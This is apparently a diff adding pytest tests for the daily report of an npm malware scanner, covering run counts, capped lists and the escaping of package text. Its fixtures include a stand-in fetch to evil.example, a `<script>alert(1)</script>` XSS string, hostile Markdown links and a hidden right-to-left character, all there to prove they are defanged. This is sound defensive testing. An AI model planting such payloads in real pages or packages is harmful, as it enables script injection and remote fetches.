@@ -1,0 +1,358 @@
+"""The daily summary: what it counts, what it lists, and that package text in it is inert."""
+
+from __future__ import annotations
+
+from datetime import UTC, date, datetime, timedelta
+from pathlib import Path
+
+from conftest import linkable, make_report, prose, report_entry
+from kitsunox.core.models import Evidence, EvidenceKind, Finding, Severity
+from kitsunox.evaluation.ledger import LIVE_DIR
+from kitsunox.evaluation.live import LiveReport, LogLine, Missed, live_paths
+from kitsunox.notify import TickRecord, append_tick
+from kitsunox.reporting.daily import (
+    MAX_MISSES,
+    MAX_VERSIONS,
+    _entry_lines,
+    complete_days,
+    day_inputs,
+    evidence_line,
+    newest_live,
+    render_day,
+    runs_of_day,
+)
+from kitsunox.reporting.report import Report, ReportEntry, ScoreTerm
+
+DAY = date(2026, 12, 16)
+T0 = datetime(2026, 12, 16, 0, 5, tzinfo=UTC)
+
+
+def run_id(hour: int, day: date = DAY) -> str:
+    return f"{day:%Y%m%d}T{hour:02d}0500Z-npm"
+
+
+def write_report(root: Path, report: Report) -> None:
+    path = root / "runs" / report.run_id / "report" / "report.json"
+    path.parent.mkdir(parents=True, exist_ok=True)
+    path.write_text(report.model_dump_json())
+
+
+def tick(hour: int, **fields: object) -> TickRecord:
+    values: dict[str, object] = {
+        "started": T0 + timedelta(hours=hour),
+        "minutes": 20.0,
+        "run_id": run_id(hour),
+        "versions": 5000,
+        "chained": True,
+        "reports": (run_id(hour),),
+        "disk_free_gb": 900.0 - hour,
+        "disk_lowest_gb": 899.0 - hour,
+    }
+    values.update(fields)
+    return TickRecord.model_validate(values)
+
+
+def finding(rule: str, title: str, *evidence: Evidence, weight: float = 5.0) -> Finding:
+    return Finding(
+        rule_id=rule,
+        rule_version=1,
+        severity=Severity.HIGH,
+        weight=weight,
+        title=title,
+        explanation="explained",
+        evidence=evidence,
+    )
+
+
+def with_findings(entry: ReportEntry, *findings: Finding) -> ReportEntry:
+    terms = tuple(
+        ScoreTerm(rule_id=f.rule_id, severity=f.severity, weight=f.weight, count=1)
+        for f in sorted(findings, key=lambda f: -f.weight)
+    )
+    return entry.model_copy(
+        update={
+            "findings": findings,
+            "stages": tuple("Stage 2: static" for _ in findings),
+            "score_terms": terms,
+        }
+    )
+
+
+def test_a_day_counts_ticks_runs_releases_reports_and_disk(tmp_path: Path) -> None:
+    for record in (
+        tick(0),
+        tick(1, failed=("queue",)),
+        tick(2, run_id=None, versions=0, reports=(), chained=None),  # offline
+        TickRecord(started=T0 + timedelta(hours=3), minutes=1, crashed="ValueError at x.py:1 f"),
+        tick(4, chained=False, transient_skipped=3),
+        tick(5, started=T0 - timedelta(hours=1)),  # the day before: not counted
+    ):
+        append_tick(tmp_path / "state", record)
+    write_report(tmp_path, make_report(run_id(0), report_entry(1, "a", "1.0.0", 9, Severity.HIGH)))
+    write_report(
+        tmp_path,
+        make_report(
+            run_id(1),
+            report_entry(1, "a", "1.0.0", 11, Severity.HIGH),  # again, higher: counted once
+            report_entry(2, "b", "2.0.0", 6, Severity.MEDIUM),
+        ),
+    )
+    (tmp_path / "runs" / run_id(4)).mkdir()  # no report (its stages didn't finish)
+    (tmp_path / "runs" / "notes").mkdir()  # not a run
+    text = render_day(tmp_path, DAY)
+    assert text.startswith("# Kitsunox daily summary: 2026-12-16 (UTC)\n")
+    assert (
+        "- Ticks: 5 (1 crashed, 1 with failed steps, 1 offline or an outage, nothing written)"
+        in text
+    )
+    assert "  - crashed: ValueError at x.py:1 f x1" in text
+    assert "  - failed steps: queue x1" in text
+    assert "- Runs: 3, 2 with a report; **1 not chained**" in text
+    assert "- Releases seen: 15,000 (3 packages skipped on the network" in text
+    assert "- Reported: 2 versions in 2 packages" in text
+    assert "- Disk free: 896.0 GB at the last tick (lowest 895.0 GB)" in text
+    assert text.count("`a@1.0.0`") == 1
+    assert f"`a@1.0.0`: score 11, high (run `{run_id(1)}`, rank 1)" in text
+    assert text.index("`a@1.0.0`") < text.index("`b@2.0.0`")  # highest score first
+    assert "No live evaluation has run yet" in text
+    assert render_day(tmp_path, DAY) == text  # a complete day: the same bytes every time
+
+
+def test_a_day_without_ticks_says_collection_was_down(tmp_path: Path) -> None:
+    text = render_day(tmp_path, DAY)
+    assert "- No tick ran: collection was down or not scheduled." in text
+    assert "## Reported versions\n\nNone." in text
+
+
+def test_today_so_far_names_its_time(tmp_path: Path) -> None:
+    text = render_day(tmp_path, DAY, as_of=T0 + timedelta(hours=13, minutes=7))
+    assert text.startswith("# Kitsunox today so far: 2026-12-16 (UTC), as of 13:12 UTC\n")
+
+
+def test_the_list_is_capped_and_says_how_many_were_left_out(tmp_path: Path) -> None:
+    entries = [
+        report_entry(i, f"p{i:03d}", "1.0.0", 100 - i * 0.5, Severity.LOW)
+        for i in range(1, MAX_VERSIONS + 8)
+    ]
+    write_report(tmp_path, make_report(run_id(3), *entries))
+    text = render_day(tmp_path, DAY)
+    assert f"Highest score first; the first {MAX_VERSIONS} of {MAX_VERSIONS + 7}." in text
+    assert "... and 7 more versions left out of this list." in text
+    assert "`p050@1.0.0`" in text and "`p051@1.0.0`" not in text
+    assert len(text.encode()) < 40_000
+
+
+def test_rules_and_one_evidence_line() -> None:
+    snippet = "@@ -1 +1 @@\n-old()\n+fetch('https://evil.example/x')\n"
+    entry = with_findings(
+        report_entry(1, "x", "1.0.0", 9, Severity.HIGH),
+        finding("static.network", "Network access", weight=2.0),
+        finding(
+            "npm.install-hook",
+            "Install script added",
+            Evidence(kind=EvidenceKind.FILE_SPAN, path="index.js", line_start=3, snippet=snippet),
+        ),
+    )
+    assert evidence_line(entry) == (
+        "Install script added: index.js:3: `fetch('hxxps://evil[.]example/x')`"
+    )
+    manifest = with_findings(
+        entry,
+        finding(
+            "npm.install-hook",
+            "Install script added",
+            Evidence(
+                kind=EvidenceKind.MANIFEST_FIELD,
+                path="package.json:scripts.postinstall",
+                after="node i.js\nmore",
+            ),
+        ),
+    )
+    assert evidence_line(manifest) == (
+        "Install script added: package.json:scripts.postinstall: `node i.js`"
+    )
+    bare = with_findings(entry, finding("npm.new-package", "New package"))
+    assert evidence_line(bare) == "New package: explained"
+    assert evidence_line(report_entry(1, "x", "1.0.0", 9, Severity.HIGH)) is None
+
+
+def test_more_than_five_rules_are_counted() -> None:
+    findings = [finding(f"r.{i}", "t", weight=10 - i) for i in range(7)]
+    entry = with_findings(report_entry(1, "x", "1.0.0", 9, Severity.HIGH), *findings)
+    (_, rules, _) = _entry_lines(entry, run_id(0))
+    assert rules == "  - rules: `r.0`, `r.1`, `r.2`, `r.3`, `r.4` (+2)"
+
+
+HOSTILE_NAME = "evil.example\u202e"
+HOSTILE_SNIPPET = (
+    "x`` <script>alert(1)</script> [a](https://evil.example/p) www.evil.example "
+    "me@evil.example 198.51.100.7 ![i](http://198.51.100.7/i.png) " + "A" * 400
+)
+
+
+def test_package_text_is_escaped_trimmed_and_defanged(tmp_path: Path) -> None:
+    entry = with_findings(
+        report_entry(1, HOSTILE_NAME, "1.0.0-https://x.example", 9, Severity.HIGH),
+        finding(
+            "static.network",
+            "Title with **bold** and http://evil.example",
+            Evidence(
+                kind=EvidenceKind.FILE_SPAN,
+                path="lib/<b>[x](https://evil.example).js",
+                line_start=1,
+                snippet=HOSTILE_SNIPPET,
+            ),
+        ),
+    )
+    write_report(tmp_path, make_report(run_id(0), entry))
+    text = render_day(tmp_path, DAY)
+    # Code spans are never linked; outside them, nothing is linkable either.
+    assert not linkable(prose(text)), linkable(prose(text))
+    outside = prose(text)  # inside a code span, `<script>` and `[a](...)` are shown as text
+    assert "<script>" not in outside and "<b>" not in outside
+    assert "](" not in outside.replace("\\](", "")  # no Markdown link survives
+    assert "\u202e" not in text and "1 hidden character removed" in text
+    assert "evil[.]example" in text and "198.51.100[.]7" in text and "me[@]evil[.]example" in text
+    assert "A" * 200 not in text  # cut short
+    line = next(x for x in text.splitlines() if x.startswith("  - evidence:"))
+    assert "```" in line  # the snippet's double backtick can't close its span
+    assert "\\*\\*bold\\*\\*" in line  # the title is escaped Markdown
+
+
+def live_report(dataset: str, malicious: tuple[str, ...], misses: tuple[Missed, ...]) -> LiveReport:
+    return LiveReport(
+        dataset=dataset,
+        dataset_sha256="0",
+        as_of=T0,
+        headline_d=7,
+        windows={},
+        timing={},
+        unfinished_runs=0,
+        unfinished_changes=0,
+        pending_runs=0,
+        misses=misses,
+        malicious=malicious,
+    )
+
+
+def missed(name: str, run: str, *osv: str) -> Missed:
+    return Missed(
+        name=name,
+        version="1.0.0",
+        run_id=run,
+        shape="A",
+        cause="not read by Stage 2",
+        osv=osv,
+        verdict=None,
+        tarball=True,
+        score=0.0,
+    )
+
+
+def log_line(dataset: str, built_at: datetime) -> LogLine:
+    return LogLine(
+        built_at=built_at,
+        dataset=dataset,
+        dataset_sha256=dataset,
+        label_set=dataset.removeprefix("live-"),
+        versions=1000,
+        malicious=40,
+        reported_malicious=12,
+        recall=0.3,
+        precision=None,
+        newly_labeled=2,
+        newly_reported=1,
+    )
+
+
+def write_live(root: Path, *builds: tuple[LogLine, LiveReport | None]) -> None:
+    live = root / LIVE_DIR
+    live.mkdir(parents=True, exist_ok=True)
+    with (live / "log.jsonl").open("a") as log:
+        for line, report in builds:
+            log.write(line.model_dump_json() + "\n")
+            if report is not None:
+                path = live_paths(live, line.dataset)[0]
+                path.parent.mkdir(parents=True, exist_ok=True)
+                path.write_text(report.model_dump_json())
+
+
+def test_osv_labelled_misses_new_ones_first(tmp_path: Path) -> None:
+    old = missed("old", run_id(1, DAY - timedelta(days=3)), "MAL-2026-1")
+    fresh = missed("fresh", run_id(1, DAY - timedelta(days=5)), "MAL-2026-2", "GHSA-x")
+    verdict_only = missed("judged", run_id(2))  # a verdict, no OSV record: not listed
+    hostile = missed("me@evil.example", run_id(2), "MAL-[x](https://evil.example)")
+    write_live(
+        tmp_path,
+        (log_line("live-a", T0 - timedelta(days=1)), live_report("live-a", ("old@1.0.0",), ())),
+        (
+            log_line("live-b", T0 + timedelta(hours=2)),
+            live_report(
+                "live-b",
+                ("old@1.0.0", "fresh@1.0.0", "me@evil.example@1.0.0"),
+                (old, fresh, verdict_only, hostile),
+            ),
+        ),
+        (log_line("live-c", T0 + timedelta(days=1)), None),  # built the day after: not used
+    )
+    text = render_day(tmp_path, DAY)
+    assert "`live-b`, built 2026-12-16 02:05 UTC: 12 of 40 flag-worthy versions reported (30%)" in (
+        text
+    )
+    assert "3 OSV-labelled versions not reported, 2 new in this build." in text
+    listed = [x for x in text.splitlines() if x.startswith("- `")]
+    assert [x.split("`")[1] for x in listed] == [
+        "me[@]evil[.]example@1.0.0",
+        "fresh@1.0.0",
+        "old@1.0.0",
+    ]
+    assert "**new**" in listed[1] and "**new**" not in listed[2]
+    assert "`MAL-[x](hxxps://evil[.]example)`" in listed[0]
+    assert "`MAL-2026-2`, `GHSA-x`; run" in listed[1] and "; tarball kept" in listed[1]
+    assert not linkable(prose(text))
+    # The day after: build c, whose report is gone.
+    later = render_day(tmp_path, DAY + timedelta(days=1))
+    assert "`live-c`" in later and "missing or unreadable" in later
+
+
+def test_misses_are_capped_and_new_is_unknown_without_the_earlier_report(tmp_path: Path) -> None:
+    many = tuple(missed(f"m{i:02d}", run_id(i % 24), "MAL-1") for i in range(MAX_MISSES + 4))
+    write_live(
+        tmp_path,
+        (log_line("live-a", T0 - timedelta(days=1)), None),
+        (log_line("live-b", T0), live_report("live-b", (), many)),
+    )
+    live = newest_live(tmp_path / LIVE_DIR, DAY)
+    assert live is not None and live.new is None
+    text = render_day(tmp_path, DAY)
+    assert "(which are new is unknown: no earlier build)" in text
+    assert f"; the first {MAX_MISSES} listed." in text and "... and 4 more" in text
+
+
+def test_the_first_build_counts_every_label_as_new(tmp_path: Path) -> None:
+    write_live(tmp_path, (log_line("live-a", T0), live_report("live-a", ("x@1.0.0",), ())))
+    live = newest_live(tmp_path / LIVE_DIR, DAY)
+    assert live is not None and live.new == frozenset({"x@1.0.0"})
+    assert "Every OSV-labelled version it holds was reported." in render_day(tmp_path, DAY)
+    assert newest_live(tmp_path / LIVE_DIR, DAY - timedelta(days=1)) is None
+
+
+def test_runs_of_a_day_and_unreadable_reports(tmp_path: Path) -> None:
+    for name in (run_id(5), run_id(1), run_id(1, DAY + timedelta(days=1)), "x-npm"):
+        (tmp_path / "runs" / name).mkdir(parents=True)
+    assert runs_of_day(tmp_path / "runs", DAY) == (run_id(1), run_id(5))
+    assert runs_of_day(tmp_path / "nothing", DAY) == ()
+    path = tmp_path / "runs" / run_id(1) / "report" / "report.json"
+    path.parent.mkdir()
+    path.write_text("{")
+    inputs = day_inputs(tmp_path, DAY)
+    assert inputs.runs == (run_id(1), run_id(5)) and inputs.reports == ()
+
+
+def test_complete_days() -> None:
+    ticks = [tick(0, started=datetime(2026, 12, 10, 23, 0, tzinfo=UTC))]
+    today = date(2026, 12, 14)
+    assert complete_days(ticks, today, back=7) == [date(2026, 12, d) for d in (10, 11, 12, 13)]
+    assert complete_days(ticks, today, back=2) == [date(2026, 12, 12), date(2026, 12, 13)]
+    assert complete_days(ticks, date(2026, 12, 10), back=7) == []  # the first day isn't over
+    assert complete_days([], today, back=7) == []
